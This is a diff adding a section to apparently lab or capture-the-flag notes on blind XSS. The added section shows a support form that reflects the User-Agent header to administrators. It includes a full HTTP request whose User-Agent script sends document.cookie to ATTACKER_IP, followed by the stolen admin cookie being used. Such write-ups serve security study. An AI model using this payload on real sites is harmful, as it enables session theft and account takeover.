@@ -282,6 +282,41 @@ sudo php -S 0.0.0.0:80
 
 ## Blind XSS Detection
 
+### Support form User-Agent reviewed by an administrator
+
+Submitting a support message containing `<br>test message` produced a "Hacking Attempt Detected" response. The response said the browser information was sent to administrators and displayed the submitted request headers under "Client Request Information," including `User-Agent`:
+
+```text
+Hacking Attempt Detected
+Your IP address has been flagged, a report with your browser information
+has been sent to the administrators for investigation.
+
+Client Request Information:
+Method: POST
+URL: http://TARGET:5000/support
+User-Agent: Mozilla/5.0 ...
+```
+
+That error page exposed the injection point. Replacing `User-Agent` with `<script>alert(1)</script>` in Burp produced a browser alert showing `1`. The observed cookie-stealing submission used the same form body, with HTML in `message` to trigger the error page:
+
+```http
+POST /support HTTP/1.1
+Host: TARGET:5000
+Content-Type: application/x-www-form-urlencoded
+User-Agent: <script>document.location='http://ATTACKER_IP/steal.php?c='+document.cookie;</script>
+Cookie: is_admin=USER_COOKIE
+
+fname=jack&lname=jack&email=jack%40gmail.com&phone=1234332345&message=%3Cbr%3Etest+message
+```
+
+The HTTP listener received a request for the cookie URL:
+
+```text
+GET /steal.php?c=is_admin=USER_COOKIE
+```
+
+The observed run also yielded an `is_admin` cookie for `admin`, which gave access when applied in the browser.
+
 ### Remote Script Loading (per field)
 
 ```html
